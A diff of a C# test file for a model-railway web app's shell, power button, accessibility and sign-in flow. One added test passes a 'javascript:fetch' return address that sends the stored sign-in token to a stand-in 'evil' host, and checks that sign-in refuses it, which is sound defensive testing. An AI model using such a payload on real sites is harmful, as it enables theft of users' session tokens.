@@ -9,6 +9,7 @@ using DCCRailway.Web.State;
 using DCCRailway.Web.Test.Fakes;
 using Microsoft.AspNetCore.Components;
 using Microsoft.Extensions.DependencyInjection;
+using Microsoft.Extensions.Logging;
 using Radzen;
 
 namespace DCCRailway.Web.Test;
@@ -69,38 +70,48 @@ public class ShellTests {
     }
 
     [Test]
-    public async Task Power_button_reads_on_and_turns_power_off() {
+    public async Task Power_on_offers_to_turn_power_off() {
         SetRailway("x", true, true);
         var cut = await RenderShellAsync();
 
-        var power = Power(cut);
         Assert.Multiple(() => {
-            Assert.That(power.TextContent.Trim(), Is.EqualTo("Power on"));
-            Assert.That(power.HasAttribute("disabled"), Is.False);
+            Assert.That(PowerState(cut).TextContent.Trim(), Is.EqualTo("Power on"));
+            Assert.That(Power(cut).TextContent.Trim(), Is.EqualTo("Turn power off"));
+            Assert.That(Power(cut).HasAttribute("disabled"), Is.False);
+            Assert.That(Power(cut).HasAttribute("title"), Is.False, "nothing hides in a tooltip");
         });
-        power.Click();
+        Power(cut).Click();
 
-        cut.WaitForAssertion(() => Assert.That(_control.Calls, Has.Some.Matches<(string Method, object?[] Args)>(c =>
-            c.Method == "SetPowerAsync" && c.Args.SequenceEqual(new object?[] { false, null }))), Wait);
+        cut.WaitForAssertion(() => Assert.That(_control.Calls.Single(c => c.Method == "SetPowerAsync").Args, Is.EqualTo(new object?[] { false, null })), Wait);
     }
 
     [Test]
-    public async Task Power_button_reads_off_and_turns_power_on() {
+    public async Task Power_off_offers_to_turn_power_on() {
         SetRailway("x", false, false);
         var cut = await RenderShellAsync();
 
-        Assert.That(Power(cut).TextContent.Trim(), Is.EqualTo("Power off"));
+        Assert.Multiple(() => {
+            Assert.That(PowerState(cut).TextContent.Trim(), Is.EqualTo("Power off"));
+            Assert.That(Power(cut).TextContent.Trim(), Is.EqualTo("Turn power on"));
+        });
         Power(cut).Click();
 
         cut.WaitForAssertion(() => Assert.That(_control.Calls.Single(c => c.Method == "SetPowerAsync").Args, Is.EqualTo(new object?[] { true, null })), Wait);
     }
 
     [Test]
-    public async Task Power_not_known_when_a_connection_has_not_reported() {
+    public async Task Power_not_known_with_connections_offers_to_turn_power_on() {
         SetRailway("x", true, null);
         var cut = await RenderShellAsync();
 
-        Assert.That(Power(cut).TextContent.Trim(), Is.EqualTo("Power not known"));
+        Assert.Multiple(() => {
+            Assert.That(PowerState(cut).TextContent.Trim(), Is.EqualTo("Power not known"));
+            Assert.That(Power(cut).TextContent.Trim(), Is.EqualTo("Turn power on"));
+            Assert.That(Power(cut).HasAttribute("disabled"), Is.False);
+        });
+        Power(cut).Click();
+
+        cut.WaitForAssertion(() => Assert.That(_control.Calls.Single(c => c.Method == "SetPowerAsync").Args, Is.EqualTo(new object?[] { true, null })), Wait);
     }
 
     [Test]
@@ -109,20 +120,64 @@ public class ShellTests {
         var cut = await RenderShellAsync();
 
         Assert.Multiple(() => {
-            Assert.That(Power(cut).TextContent.Trim(), Is.EqualTo("Power not known"));
+            Assert.That(PowerState(cut).TextContent.Trim(), Is.EqualTo("Power not known"));
             Assert.That(Power(cut).HasAttribute("disabled"), Is.True);
         });
     }
 
     [Test]
-    public async Task The_power_button_follows_the_railway() {
+    public async Task The_power_state_describes_the_button() {
+        SetRailway("x", true);
+        var cut = await RenderShellAsync();
+
+        Assert.Multiple(() => {
+            Assert.That(PowerState(cut).Id, Is.Not.Empty);
+            Assert.That(Power(cut).GetAttribute("aria-describedby"), Is.EqualTo(PowerState(cut).Id));
+            Assert.That(Power(cut).HasAttribute("aria-pressed"), Is.False, "an action, not a toggle");
+        });
+    }
+
+    [Test]
+    public async Task The_power_state_follows_the_railway() {
         SetRailway("x", true);
         var cut = await RenderShellAsync();
 
         SetRailway("x", false);
         await _control.RaiseAsync(new PowerChanged("c0", false));
 
-        cut.WaitForAssertion(() => Assert.That(Power(cut).TextContent.Trim(), Is.EqualTo("Power off")), Wait);
+        cut.WaitForAssertion(() => Assert.Multiple(() => {
+            Assert.That(PowerState(cut).TextContent.Trim(), Is.EqualTo("Power off"));
+            Assert.That(Power(cut).TextContent.Trim(), Is.EqualTo("Turn power on"));
+        }), Wait);
+    }
+
+    [Test]
+    public async Task No_snapshot_yet_is_not_known_and_not_an_error() {
+        var log = new CapturingLogger<TopBar>();
+        _ctx.Services.AddSingleton<ILogger<TopBar>>(log);
+        SetRailway("x", true);
+        _control.SnapshotError = new InvalidOperationException(StateMirror.UnavailableText);
+        var cut = await RenderShellAsync();
+
+        Assert.Multiple(() => {
+            Assert.That(PowerState(cut).TextContent.Trim(), Is.EqualTo("Power not known"));
+            Assert.That(log.Entries, Is.Empty);
+        });
+    }
+
+    [Test]
+    public async Task Another_failure_to_read_the_railway_is_logged() {
+        var log = new CapturingLogger<TopBar>();
+        _ctx.Services.AddSingleton<ILogger<TopBar>>(log);
+        SetRailway("x", true);
+        _control.SnapshotError = new NullReferenceException("a bug");
+        var cut = await RenderShellAsync();
+
+        Assert.Multiple(() => {
+            Assert.That(PowerState(cut).TextContent.Trim(), Is.EqualTo("Power not known"));
+            Assert.That(log.Entries, Has.Some.Matches<(LogLevel Level, string Message, Exception? Exception)>(e =>
+                e.Level == LogLevel.Error && e.Exception is NullReferenceException));
+        });
     }
 
     [Test]
@@ -229,7 +284,8 @@ public class ShellTests {
         var cut = RenderLayout();
 
         Assert.Multiple(() => {
-            Assert.That(cut.Find("main").TextContent, Does.Contain("Connecting"));
+            Assert.That(cut.Find(".dcc-waiting").TextContent, Is.EqualTo("Connecting"));
+            Assert.That(cut.Find(".dcc-waiting").ParentElement!.GetAttribute("role"), Is.EqualTo("status"));
             Assert.That(cut.FindAll(".dcc-topbar"), Is.Empty);
             Assert.That(cut.Markup, Does.Not.Contain("The page"));
         });
@@ -244,7 +300,7 @@ public class ShellTests {
 
         var cut = RenderLayout();
 
-        cut.WaitForAssertion(() => Assert.That(cut.Find("main").TextContent, Does.Contain("Cannot reach the server. Trying again.")), Wait);
+        cut.WaitForAssertion(() => Assert.That(cut.Find(".dcc-waiting").TextContent, Is.EqualTo("Cannot reach the server. Trying again.")), Wait);
     }
 
     [Test]
@@ -275,6 +331,24 @@ public class ShellTests {
             Assert.That(navigations, Is.EqualTo(0));
             Assert.That(cut.Markup, Does.Contain("The page"));
             Assert.That(cut.FindAll(".dcc-topbar"), Is.Empty);
+        });
+    }
+
+    [Test]
+    public void The_sign_in_page_in_another_case_does_not_navigate_either() {
+        _session = Sessions.New(_control, new FakeServerHandler());
+        _ctx.Services.AddSingleton(_session);
+        var nav = _ctx.Services.GetRequiredService<NavigationManager>();
+        nav.NavigateTo("SIGN-IN");
+        var navigations = 0;
+        nav.LocationChanged += (_, _) => navigations++;
+
+        var cut = RenderLayout();
+
+        cut.WaitForAssertion(() => Assert.That(_session.Status, Is.EqualTo(SessionStatus.NeedsToken)), Wait);
+        Assert.Multiple(() => {
+            Assert.That(navigations, Is.EqualTo(0));
+            Assert.That(cut.Markup, Does.Contain("The page"));
         });
     }
 
@@ -331,6 +405,21 @@ public class ShellTests {
     }
 
     [Test]
+    public async Task Signing_in_never_runs_a_script_address() {
+        _session = Sessions.New(_control, new FakeServerHandler());
+        _ctx.Services.AddSingleton(_session);
+        await _ctx.Renderer.Dispatcher.InvokeAsync(() => _session.StartAsync(CancellationToken.None));
+        var nav = _ctx.Services.GetRequiredService<NavigationManager>();
+        nav.NavigateTo("sign-in?return=" + Uri.EscapeDataString("/javascript:fetch('//evil/?'+localStorage['dcc.token'])"));
+        var cut = _ctx.Render<SignIn>();
+
+        cut.Find("input").Change("s3cret");
+        cut.Find("form").Submit();
+
+        Assert.That(() => nav.Uri, Is.EqualTo(nav.BaseUri).After(5000, 10));
+    }
+
+    [Test]
     public async Task A_refused_token_is_said_so_on_the_sign_in_page() {
         _session = Sessions.New(_control, new FakeServerHandler());
         _ctx.Services.AddSingleton(_session);
@@ -340,7 +429,11 @@ public class ShellTests {
         cut.Find("input").Change("wrong");
         cut.Find("form").Submit();
 
-        cut.WaitForAssertion(() => Assert.That(cut.Find(".dcc-sign-in-message").TextContent.Trim(), Is.EqualTo("That token was not accepted")), Wait);
+        cut.WaitForAssertion(() => {
+            var message = cut.Find(".dcc-sign-in-message");
+            Assert.That(message.TextContent.Trim(), Is.EqualTo("That token was not accepted"));
+            Assert.That(message.ParentElement!.GetAttribute("role"), Is.EqualTo("alert"), "in an alert region that is always there");
+        }, Wait);
     }
 
     // ---- helpers
@@ -363,6 +456,8 @@ public class ShellTests {
         _ctx.Render<MainLayout>(layout => layout.Add(l => l.Body, page => page.AddMarkupContent(0, "<p>The page</p>")));
 
     private static IElement Power(IRenderedComponent<MainLayout> cut) => cut.Find(".dcc-topbar button.dcc-power");
+
+    private static IElement PowerState(IRenderedComponent<MainLayout> cut) => cut.Find(".dcc-topbar .dcc-power-state");
 
     private static IElement StopAll(IRenderedComponent<MainLayout> cut) => cut.Find(".dcc-topbar button.dcc-stop-all");
 
